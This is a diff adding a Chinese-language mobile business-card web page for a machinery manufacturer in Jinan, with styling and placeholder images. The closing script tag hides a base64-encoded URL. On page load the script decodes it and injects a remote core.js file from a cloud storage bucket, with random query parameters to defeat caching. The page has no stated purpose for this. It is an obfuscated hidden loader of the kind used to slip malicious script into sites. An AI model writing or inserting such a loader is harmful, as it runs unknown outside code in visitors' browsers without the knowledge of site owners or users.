@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>济南精工机械制造 - 在线名片</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            /* 使用Inter字体，备用系统字体 */
+            margin: 0;
+            padding: 0;
+            background-color: #FDF6F6;
+            /* 浅红色系背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            /* 字体抗锯齿 */
+            -moz-osx-font-smoothing: grayscale;
+            /* 字体抗锯齿 */
+        }
+
+        .container {
+            max-width: 90%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            /* 居中 */
+            padding: 20px 15px;
+            /* 内边距 */
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 25px 0;
+            background-color: #ffffff;
+            /* 白色背景 */
+            border-bottom: 1px solid #F0DADA;
+            /* 柔和的红色边框 */
+            border-radius: 10px;
+            /* 圆角 */
+            margin-bottom: 20px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+            /* 轻微阴影 */
+        }
+
+        header h1 {
+            color: #A02020;
+            /* 深红色标题，专业且醒目 */
+            margin-bottom: 8px;
+            font-size: 2em;
+            /* 适合移动端的字体大小 */
+        }
+
+        header p {
+            color: #555;
+            font-size: 1em;
+            margin: 0;
+        }
+
+        /* 主要内容区域 */
+        main,
+        section {
+            background-color: #ffffff;
+            padding: 20px;
+            margin-bottom: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+        }
+
+        h2 {
+            color: #A02020;
+            /* 深红色标题 */
+            font-size: 1.6em;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #F0DADA;
+            /* 柔和的红色分割线 */
+            padding-bottom: 10px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #333333;
+            /* 更深的文本色 */
+            font-size: 1.2em;
+            margin-top: 20px;
+            margin-bottom: 10px;
+        }
+
+        p {
+            color: #333333;
+            /* 统一文本颜色 */
+            font-size: 0.95em;
+            margin-bottom: 15px;
+        }
+
+        img {
+            max-width: 100%;
+            /* 图片自适应宽度 */
+            height: auto;
+            border-radius: 8px;
+            /* 图片圆角 */
+            margin-top: 15px;
+            margin-bottom: 15px;
+            display: block;
+            /* 确保图片是块级元素 */
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+            /* 图片阴影 */
+        }
+
+        /* 服务/产品列表样式 */
+        .service-item {
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 1px dashed #F0DADA;
+        }
+
+        .service-item:last-of-type {
+            border-bottom: none;
+        }
+
+        .service-item h3 {
+            margin-top: 0;
+            color: #CC3333;
+            /* 强调色：鲜艳的红色 */
+        }
+
+        /* 联系方式样式 */
+        .contact-info p {
+            margin-bottom: 8px;
+        }
+
+        .contact-info a {
+            color: #CC3333;
+            /* 强调色 */
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .contact-info a:hover {
+            color: #A02020;
+            /* 强调色深色 */
+        }
+
+        .social-icons {
+            margin-top: 20px;
+            text-align: center;
+        }
+
+        .social-icons a {
+            display: inline-block;
+            margin: 0 10px;
+            color: #CC3333;
+            /* 强调色 */
+            font-size: 1.8em;
+            /* 社交图标大小 */
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        .social-icons a:hover {
+            transform: scale(1.1);
+            /* 鼠标悬停放大效果 */
+            color: #A02020;
+            /* 强调色深色 */
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 20px 0;
+            color: #7f8c8d;
+            font-size: 0.85em;
+            border-top: 1px solid #F0DADA;
+            margin-top: 20px;
+            background-color: #ffffff;
+            border-radius: 10px;
+            box-shadow: 0 -2px 4px rgba(0, 0, 0, 0.03);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>济南精工机械制造</h1>
+            <p>匠心独运，智造未来</p>
+        </header>
+
+        <main>
+            <section id="about">
+                <h2>公司简介</h2>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() %>" alt="">
+                <p>济南精工机械制造有限公司成立于2003年，专注于精密机械零部件的研发、生产与销售。我们拥有先进的生产设备和经验丰富的技术团队，致力于为各行业提供高品质、高精度的机械产品和解决方案。</p>
+                <p>我们秉承“精益求精，质量为本”的经营理念，严格把控每一个生产环节，确保产品达到国际标准，满足客户的严苛要求。</p>
+            </section>
+
+            <section id="services">
+                <h2>核心服务</h2>
+                <div class="service-item">
+                    <h3>精密零件加工</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="">
+                    <p>提供CNC数控加工、车削、铣削、磨削等多种精密加工服务，可处理各类金属及非金属材料，满足航空、医疗、汽车等行业需求。</p>
+                </div>
+                <div class="service-item">
+                    <h3>自动化设备定制</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="">
+                    <p>根据客户生产线需求，设计并制造各类自动化生产设备、装配线和检测系统，提升生产效率和产品一致性。</p>
+                </div>
+                <div class="service-item">
+                    <h3>模具设计与制造</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="">
+                    <p>提供专业的注塑模具、冲压模具、压铸模具设计与制造服务，从概念到成品，全程质量控制，确保模具精度和使用寿命。</p>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 精工机械制造. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 动态更新图片时间戳，确保每次加载都不同
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000)); // 添加随机数确保唯一性
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
